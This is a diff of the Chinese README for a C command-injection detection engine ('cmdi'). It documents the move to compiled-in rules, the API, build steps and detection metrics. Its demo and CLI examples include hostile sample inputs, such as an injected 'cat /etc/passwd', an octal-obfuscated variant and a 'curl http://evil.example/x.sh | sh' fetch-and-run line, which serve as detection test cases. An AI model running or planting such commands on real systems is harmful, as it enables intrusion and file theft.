@@ -1,8 +1,10 @@
-# cmdi — 高性能命令注入检测引擎（V3.6.0）
+# cmdi — 高性能命令注入检测引擎（V4.0.0，规则即代码）
 
 `cmdi` 是一个纯 C11 的命令注入检测引擎：输入**单条待检查文本**（参数值、脚本片段或命令串），输出风险分、等级、命中原因与语法诊断位图。
 
 **本仓库只做引擎**：不包含 HTTP 协议解析、WAF 适配层、HTTP 检测服务或压测工具；请求取参、URL/JSON/Unicode 解码、分块/压缩处理等均由调用方（WAF/网关/应用）完成。
+
+**规则即代码**：437 条命令规则表与评分配置（权重 LUT、类别邻接矩阵、特性位、评分参数）直接以 C 源码表项编译进引擎库（`src/cmdi_rules_data.c`），不维护 YAML，也不生成/加载二进制规则包；调整规则就是改 C 源码表项并重新编译。
 
 ## 1. 结论速览（实测）
 
@@ -11,10 +13,10 @@
 | 原始方案对照（292 条语料，阈值 60） | 原文 demo：TPR **40.6%** / FPR **3.3%** / 1 例死循环 → 当前引擎：TPR **100%（170/170）** / FPR **0.0%（0/122）** / 0 死循环 |
 | 困难正常样本（90 条：代码/SQL/日志/URL/中文等） | 误报 **0/90（0.0%）**（`corpus/benign_hard.tsv`） |
 | 语法/方言对抗（35 条全恶意） | 命中 **35/35（100%）**（保留字/赋值/子壳/ANSI-C 八进制/变量拼接/cmd 方言/`-enc` 载荷解码递归） |
-| 内存 / 延迟 | 规则包 `rules/cmdi_rules.blob` **19,088 B（18.64 KiB）**；平均 **~0.45 µs/eval**（`-O2`，混合长度语料，单线程；热路径零 `malloc`、无锁） |
-| 健壮性 | ASan/UBSan 全语料 + 30 万随机输入（含规则包加载器随机负向测试）通过；自测 **61 条正例 + 7 条规则包完整性**通过 |
-| 可维护性 | 279 个 C 函数，**圈复杂度全部 ≤ 16**（`CC>16` 0 个，均值 6.52，最高 16；lizard 统计 `src demo examples`） |
-| **职责边界** | 引擎库 `libcmdi`（parser + engine + classify/decode + ruleset）只做命令串检查，零协议依赖、零 IO、热路径零分配；共享库仅导出 **9 个** `CMDI_API` 符号 |
+| 内存 / 延迟 | 规则表 `437 × 24 B = 10,488 B`（10.24 KiB，编译进 `.rodata`）；平均 **~0.47 µs/eval**（`-O2`，混合长度语料，单线程；热路径零 `malloc`、无锁） |
+| 健壮性 | ASan/UBSan 全语料 + 30 万随机输入通过；自测 **61 条正例**通过 |
+| 可维护性 | 258 个 C 函数，**圈复杂度全部 ≤ 16**（`CC>16` 0 个，均值 6.48，最高 16；lizard 统计 `src demo examples`） |
+| **职责边界** | 引擎库 `libcmdi`（parser + engine + classify/decode + 编译进库的规则表）只做命令串检查，零协议依赖、零 IO、热路径零分配；共享库仅导出 **5 个** `CMDI_API` 符号 |
 
 > 评测为**自建、单标注**语料，用于证明相对原文的修复有效性与缺陷敏感度，不替代上线前用真实流量负样本做的阈值再校准（详见 `AUDIT.md` §3 局限）。
 
@@ -22,24 +24,24 @@
 
 | 职责 | 位置 | 说明 |
 | :--- | :--- | :--- |
-| 公共 API | `include/cmdi.h` | 不透明规则集句柄、加载/求值/信息/释放、状态码、结果结构（含 `syntax` 诊断位图） |
+| 公共 API | `include/cmdi.h` | 求值、引擎信息、等级/版本字符串（5 个导出符号）；结果结构含 `syntax` 诊断位图 |
 | 文法解析器 | `src/cmdi_parser.c` + `src/cmdi_parser.h` | 手写词法状态机 + 递归下降（`script → list → pipeline → simple`）；只产出语义回调事件，不计分、不感知规则、零 malloc |
 | 检测引擎 | `src/cmdi_engine.c` + `src/cmdi_classify.c` + `src/cmdi_decode.c`（私有契约 `src/cmdi_eval.h`） | 求值状态机/评分、词级分类与判据、混淆解码（base64/UTF-16LE/反斜杠转义/元字符扫）；不读文件、不 `malloc` |
-| 规则集 | `src/cmdi_ruleset.c` | 二进制规则包（Flat Blob v3）加载、CRC32/布局/内容校验、命令查表；不含检测逻辑 |
-| 规则数据 | `rules/rules.yaml` → `rules/cmdi_rules.blob` | 437 条规则，独立于引擎二进制分发，运行期加载 |
+| **规则即代码** | `src/cmdi_rules_data.c` + `src/cmdi_rules.c` | 437 条规则表与评分配置（C 表项）+ 按命令名二分查表；随引擎库编译 |
 | 命令行工具 | `src/cmdi_cli.c` | 独立可执行（仅链接 `libcmdi.a`）；自测/信息/单条/批量/基准/fuzz |
 | **演示程序** | `demo/cmdi_demo.c` | 仅依赖公共 API：内置演示用例、交互模式、单条、批量（`make demo`） |
-| 最小集成示例 | `examples/quickstart.c` | 约 50 行 C 代码展示“加载 → 求值 → 阈值判定”（`make example`） |
-| 评测/工具 | `tools/`、`baseline/`、`corpus/`、`results/` | 规则编译、语料生成、基线对照评测与结果 |
+| 最小集成示例 | `examples/quickstart.c` | 约 40 行 C 代码展示“求值 → 阈值判定”（`make example`） |
+| 测试数据 | `tests/selftest.tsv` | 61 条自测用例（`kind=eval`，运行期读取） |
+| 评测/工具 | `tools/`、`baseline/`、`corpus/`、`results/` | 语料生成、基线对照评测与结果 |
 
 ```
 cmdi/
 ├── include/cmdi.h           # 引擎公共 API
-├── src/                     # 引擎库源码（parser/engine/classify/decode/ruleset）+ CLI
+├── src/                     # 引擎库源码（parser/engine/classify/decode/rules）+ CLI
 ├── demo/cmdi_demo.c         # 演示程序（make demo）
 ├── examples/quickstart.c    # 最小集成示例（make example）
-├── rules/                   # rules.yaml / cmdi_rules.blob / selftest.tsv / README.md
-├── tools/                   # rulec.py、make_corpus.py、eval.py、extract_baseline.py
+├── tests/selftest.tsv       # 自测用例（运行期读取）
+├── tools/                   # make_corpus.py、eval.py、extract_baseline.py
 ├── baseline/                # 原文代码（仅用于对照评测）
 ├── corpus/                  # 标注语料（corpus.tsv / syntax_adv.tsv / benign_hard.tsv）
 ├── results/                 # report.md / metrics.json / base.tsv / fixed.tsv
@@ -50,45 +52,45 @@ cmdi/
 ## 3. 快速开始
 
 ```bash
-make all            # 生成 rules/cmdi_rules.blob + libcmdi.a/.dylib（引擎）+ build/cmdi（CLI）
+make all            # 生成 libcmdi.a/.dylib（引擎，含编译进库的规则表）+ build/cmdi（CLI）
 make demo           # 编译并运行演示程序 demo/cmdi_demo.c（内置 10 条用例）
-make test           # rulec --check + CLI --selftest（61+7）+ demo 冒烟
+make test           # CLI --selftest（61）+ --info + demo 冒烟
 make eval           # 基线对照 + 语法对抗 + 困难正常样本评测，刷新 results/
 make example        # 编译并运行最小集成示例 examples/quickstart.c
-make asan           # ASan/UBSan：自测 + 全语料 + 30 万 fuzz（含规则包加载器）
-make install        # 安装引擎库/共享库/cmdi.h/pkg-config/CLI/规则包（PREFIX 可配）
+make asan           # ASan/UBSan：自测 + 全语料 + 30 万 fuzz
+make install        # 安装引擎库/共享库/cmdi.h/pkg-config/CLI/自测用例（PREFIX 可配）
 make clean
 ```
 
-CLI（`-r` 指定规则包，默认 `$CMDI_RULES_BLOB` 或 `rules/cmdi_rules.blob`）：
+CLI：
 
 ```bash
-./build/cmdi --version                                # cmdi 3.6.0 (api 4)
-./build/cmdi --info                                   # 规则集信息（版本/规则数/槽数/blob 大小/CRC）
-./build/cmdi -r rules/cmdi_rules.blob --selftest      # 自测（用例取自 blob 同目录 selftest.tsv）
-./build/cmdi -e '127.0.0.1; cat /etc/passwd'          # 单条评估（支持 \n \t \\ 转义）
-./build/cmdi -f corpus/corpus.tsv                     # 批量：label tech score level reason cmd
-./build/cmdi -b corpus/corpus.tsv 300000              # 延迟基准
-./build/cmdi --fuzz 300000                            # 随机输入 + 损坏规则包模糊测试
+./build/cmdi --version                    # cmdi 4.0.0 (api 5)
+./build/cmdi --info                       # 引擎信息（版本/规则数/规则表大小）
+./build/cmdi --selftest                   # 自测（用例取自 $CMDI_SELFTEST_TSV 或 tests/selftest.tsv）
+./build/cmdi -e '127.0.0.1; cat /etc/passwd'   # 单条评估（支持 \n \t \\ 转义）
+./build/cmdi -f corpus/corpus.tsv         # 批量：label tech score level reason cmd
+./build/cmdi -b corpus/corpus.tsv 300000  # 延迟基准
+./build/cmdi --fuzz 300000                # 随机输入模糊测试
 ```
 
 ## 4. Demo（`demo/cmdi_demo.c`）
 
-演示程序只使用公共 API（`include/cmdi.h`），默认按 **60 告警 / 100 拦截** 给出 ALLOW/WARN/BLOCK 判定并展示 `level / score / cmd / reason / syntax`；输出为终端着色（非 tty 自动关闭）。
+演示程序只使用公共 API（`include/cmdi.h`），按 **60 告警 / 100 拦截** 给出 ALLOW/WARN/BLOCK 判定并展示 `level / score / cmd / reason / syntax`；输出为终端着色（非 tty 自动关闭）。
 
 ```bash
 make demo                                    # 内置 10 条用例（恶意/混淆/正常对照）
-./build/cmdi_demo -r rules/cmdi_rules.blob   # 同上
-./build/cmdi_demo -r rules/cmdi_rules.blob -i        # 交互模式，每行一条，:q 退出
+./build/cmdi_demo                            # 同上
+./build/cmdi_demo -i                         # 交互模式，每行一条，:q 退出
 echo 'curl http://evil.example/x.sh | sh' | ./build/cmdi_demo -i
-./build/cmdi_demo -r rules/cmdi_rules.blob -e '127.0.0.1; cat /etc/passwd'
-./build/cmdi_demo -r rules/cmdi_rules.blob -f payloads.txt   # 每行一条，# 开头跳过
+./build/cmdi_demo -e '127.0.0.1; cat /etc/passwd'
+./build/cmdi_demo -f payloads.txt            # 每行一条，# 开头跳过
 ```
 
 内置用例输出示例：
 
 ```
-cmdi demo | engine 3.6.0 | api 4 | rules 437 | checksum 0xb50f85a5
+cmdi demo | engine 4.0.0 | api 5 | rules 437 (compiled-in)
 
 [PASS] BLOCK HIGH     score=125 cmd=cat        reason=CMD_ARG_MATRIX_MATCH         syn=- | 127.0.0.1; cat /etc/passwd
 [PASS] BLOCK HIGH     score=125 cmd=cat        reason=CMD_ARG_MATRIX_MATCH         syn=ANSI_DECODE | $'\143\141\164' /etc/passwd
@@ -101,7 +103,7 @@ cmdi demo | engine 3.6.0 | api 4 | rules 437 | checksum 0xb50f85a5
 [PASS] ALLOW LOW      score=58  cmd=curl       reason=CMD_ARG_MATRIX_MATCH         syn=- | curl http://cdn.example/logo.png
 [PASS] ALLOW LOW      score=33  cmd=python     reason=CMD_ARG_MATRIX_MATCH         syn=- | python -c "print('hello')"
 
-10/10 cases passed | avg ~566 ns/eval
+10/10 cases passed | avg ~370 ns/eval
 ```
 
 ## 5. 输出判级
@@ -120,31 +122,18 @@ cmdi demo | engine 3.6.0 | api 4 | rules 437 | checksum 0xb50f85a5
 
 ## 6. 集成方式
 
-**边界契约**：`libcmdi` 的输入是**单条待检查文本**（通常由调用方提取并完成归一化解码的参数值/命令串），输出风险分与原因；HTTP 请求解析、取参、URL/JSON/Unicode/压缩解码、业务白名单均属调用方职责。
+**边界契约**：`libcmdi` 的输入是**单条待检查文本**（通常由调用方提取并完成归一化解码的参数值/命令串），输出风险分与原因；HTTP 请求解析、取参、URL/JSON/Unicode/压缩解码、业务白名单均属调用方职责。规则表编译在库内，无初始化加载步骤。
 
 ```c
 #include <cmdi.h>   /* 编译链接 build/libcmdi.a 或 -lcmdi */
 
-static cmdi_ruleset_t *g_rs; /* 启动时加载，只读，可跨线程共享 */
-
-int app_init(const char *blob_path) {
-    cmdi_status_t st = cmdi_ruleset_load_file(blob_path, &g_rs);
-    if (st != CMDI_OK) {
-        /* fail-closed：规则包损坏/版本不符时不要带着空规则启动 */
-        return -1;
-    }
-    return 0;
-}
-
 int app_check(const char *value, size_t len) {
     cmdi_result_t r;
-    cmdi_eval(g_rs, value, len, &r);   /* 零 malloc、无锁，平均 ~0.45 µs */
+    cmdi_eval(value, len, &r);         /* 零 malloc、无锁、无全局可变状态，平均 ~0.47 µs */
     if (r.score >= 100) return 2;      /* 拦截 */
     if (r.score >= 60)  return 1;      /* 告警 */
     return 0;
 }
-
-void app_fini(void) { cmdi_ruleset_free(g_rs); }
 ```
 
 完整可运行示例见 `examples/quickstart.c`（`make example`）与 `demo/cmdi_demo.c`（`make demo`）。
@@ -152,7 +141,7 @@ void app_fini(void) { cmdi_ruleset_free(g_rs); }
 ```bash
 # 方式 A：静态库（最简单，无运行期依赖）
 cc -std=c11 -Iinclude examples/quickstart.c build/libcmdi.a -o quickstart
-./quickstart rules/cmdi_rules.blob
+./quickstart
 
 # 方式 B：安装后使用 pkg-config（make install PREFIX=... 生成 cmdi.pc；macOS 动态库需 rpath）
 cc -std=c11 $(pkg-config --cflags cmdi) examples/quickstart.c \
@@ -160,28 +149,32 @@ cc -std=c11 $(pkg-config --cflags cmdi) examples/quickstart.c \
 ```
 
 - **阈值策略**：引擎只返回 `score` / `level`，不内置放行/拦截动作；调用方按业务风险选定阈值（默认口径 `>=60` 告警、`>=100` 拦截）。
-- **线程安全**：规则集加载后只读可跨线程共享；`cmdi_eval` 无全局可变状态、不分配堆内存，可任意并发调用。
-- **规则热更新**：加载新 blob 得到新 `cmdi_ruleset_t *`，原子交换指针，旧句柄在所有在途请求结束后 `cmdi_ruleset_free`。
-- **规则包拒绝语义**：`CMDI_ERR_SIZE / MAGIC / VERSION / LAYOUT / CHECKSUM / CONTENT` 明确返回，不在损坏包上继续检测。
+- **线程安全**：规则表与配置为只读常量；`cmdi_eval` 不分配堆内存，可任意并发调用。
+- **规则升级**：规则即代码，随引擎库一起编译发布（无独立规则文件与热加载）；如需多套规则，由调用方在构建期选择/裁剪 `cmdi_rules_data.c`。
 - **输入约定**：由调用方完成一次归一化解码（URL/表单 `%XX`、`+`→空格 → UTF-8），显式传 `len`，不依赖 `\0` 结尾；建议对超长参数（>8 KB）做上层限制或采样；API 文档示例类字段可按参数名/Content-Type 放行。
-- **共享库导出**：仅 `cmdi_version / cmdi_api_version / cmdi_level_name / cmdi_status_str / cmdi_eval / cmdi_ruleset_load_file / cmdi_ruleset_load_memory / cmdi_ruleset_info / cmdi_ruleset_free` 9 个符号。
+- **共享库导出**：仅 `cmdi_version / cmdi_api_version / cmdi_level_name / cmdi_eval / cmdi_info` 5 个符号。
 
-## 7. 规则维护
+## 7. 规则即代码（修改规则）
 
-```bash
-# 1) 编辑 rules/rules.yaml（格式见 rules/README.md）
-# 2) 重新编译规则包（校验名称唯一/类别合法/总数=437，自动重算 CRC32）
-python3 tools/rulec.py                 # -> rules/cmdi_rules.blob
-python3 tools/rulec.py --check         # CI：确认 blob 与 YAML 一致（不一致返回 1）
-# 3) 回归
-make test && make eval
-# 4) 部署仅需分发新的 rules/cmdi_rules.blob（引擎二进制不变）
+规则表在 `src/cmdi_rules_data.c`，按命令名字典序升序排列（供二分查找），每条规则一行：
+
+```c
+/* R(命令名, 基础分, 类别)                                  无参数档位规则 */
+/* RW(命令名, 基础分, 类别, [ARG_*] = 档位, ...)             带参数档位规则 */
+R("id", 80, CAT_QUERY),
+RW("cat", 35, CAT_FILE_READ, [ARG_PATH_SYS] = 3, [ARG_OPT_EXEC] = 1),
 ```
 
-- 规则内容（命令名/基础分/类别/参数权重）在 `rules/rules.yaml`；语法与评分配置在规则包头（`weight_lut`、邻接矩阵、`feat_flags`、`syntax_params`）。
-- 增删规则超过 437 条时需同步修改 `tools/rulec.py` 的 `EXPECTED_RULES`（槽数 1024 固定，负载上限 0.7 由编译器校验）；规则包格式变更需同时提升 `FORMAT_VERSION`（`rulec.py`、`cmdi.h`、`cmdi_internal.h` 三处一致）。
-- 当前规则包指纹：**437 条 / 19,088 B / `format_version=3` / `checksum=0xb50f85a5` / `sha256=05a1cad7aba9e65b39730c9c0388062c6d25f4c544b0e5dbb573b0e6db2a40d6`**。
-- 自测数据在 `rules/selftest.tsv`（`kind=eval|blob`），改完执行 `make test`。
+| 字段 | 取值 | 说明 |
+| :--- | :--- | :--- |
+| 命令名 | 小写 ASCII，≤63 字符，全表唯一 | 表必须保持字典序升序，否则查表失败 |
+| 基础分 | 0..100 | 无前置分隔符的首命令按 `1/4` 折扣（整段即裸侦察命令的豁免见引擎） |
+| 类别 | `CAT_*`（见 `src/cmdi_internal.h`） | 决定邻接链加分与命令能力（下载/落地/执行/解码/破坏） |
+| 参数档位 | `[ARG_PLAIN/PATH_SYS/OPT_EXEC/URL_IP/VAR_EXP/GLOB/PATH_TMP] = 1|2|3` | 同一命令取最高档，不累加；档位加分见 `weight_lut` |
+
+评分配置同样在 `cmdi_rules_data.c` 的 `cmdi_cfg` 中：`feat_flags`、`weight_lut[4]`、`adj_matrix[16][16]`、`obf_unknown_cmd`、`redirect_base`、`encoded_score`、`decode_max_depth`。
+
+修改流程：编辑 `src/cmdi_rules_data.c` → `make all` → `make test && make eval`。自测用例在 `tests/selftest.tsv`（`kind=eval`，6 列 TAB 分隔，`min/max` 为期望 score 区间），改规则后按需补充/调整用例。
 
 ## 8. 已知残余面
 
@@ -191,6 +184,7 @@ V3 已覆盖：八进制 ANSI-C（`$'\143\141\164'`）、变量拼命令名（`c
 
 ## 9. 版本与变更记录
 
+- **V4.0.0（2027-01-01）**：**规则即代码**——移除 YAML 规则源与二进制规则包（`rules/rules.yaml`、`rules/cmdi_rules.blob`、`tools/rulec.py`、运行期加载器 `src/cmdi_ruleset.c`），437 条命令规则表与评分配置改为 C 表项 `src/cmdi_rules_data.c` + 二分查表 `src/cmdi_rules.c` 直接编译进引擎库；公共 API 收敛为 5 个符号（`cmdi_eval` 不再接收规则集句柄，移除加载/释放/状态码接口，API 版本 5）；CLI 移除 `-r`，自测用例迁移至 `tests/selftest.tsv`（61 条 eval，移除 7 条 blob 完整性用例）。
 - **V3.6.0（2027-01-01）**：仓库收敛为**只做引擎**——移除 WAF HTTP 适配层（`waf/`、`include/cmdi_http.h`）、检测服务（`service/`）及 HTTP 基准；CLI 移除 `--http`/`--fuzz-http`；新增 `demo/cmdi_demo.c`（`make demo`）；引擎 API/ABI（API 4）与规则包（v3，437 条）不变。
 - **V3.5.2（2027-01-01）**：全仓 C 函数圈复杂度治理（405 → 0 个超限，CCN ≤16，均值 6.45）；解析器 `LEX_TBL[256]` 查表分派、公共助手复用；修复查表后未闭合 `!` 死循环。
 - **V3.5.1（2027-01-01）**：裸侦察命令（`id`/`whoami`）免独立折扣、`/tmp` 目录落地协同、管道字面量解码链扩展（`xxd -r`/`openssl`/解释器内联 base64/`printf` 格式串）。
